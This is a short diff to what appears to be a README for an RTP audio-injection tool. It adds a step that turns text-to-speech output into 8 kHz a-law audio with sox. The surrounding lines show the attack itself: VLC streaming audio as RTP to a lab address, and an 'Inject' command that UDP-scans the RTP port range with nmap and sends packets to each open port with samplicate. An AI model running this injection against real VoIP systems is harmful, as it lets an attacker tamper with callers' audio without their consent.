@@ -53,6 +53,10 @@ Play
 
 ``vlc -vvv tetris.au --sout '#transcode{acodec=ulaw,ab=64,scale=1,channels=1,ar=8000}:rtp{dst=192.168.0.2,port-audio=10000}'``
 
+### Transcode mp3 to alaw on air
+
+``echo 'elo elo co tam cześć' | python ivona.py | sox -t mp3 /dev/stdin -r 8000 -c 1 -b 8 -t al /dev/stdout``
+
 ### Inject
 
 ``sudo nmap -v -p 16384-32767 -sU 192.168.0.2  | awk '/open/{print $1}' | awk -F/ '{print "192.168.0.2/"$1}' | xargs ./samplicate -p 7654``
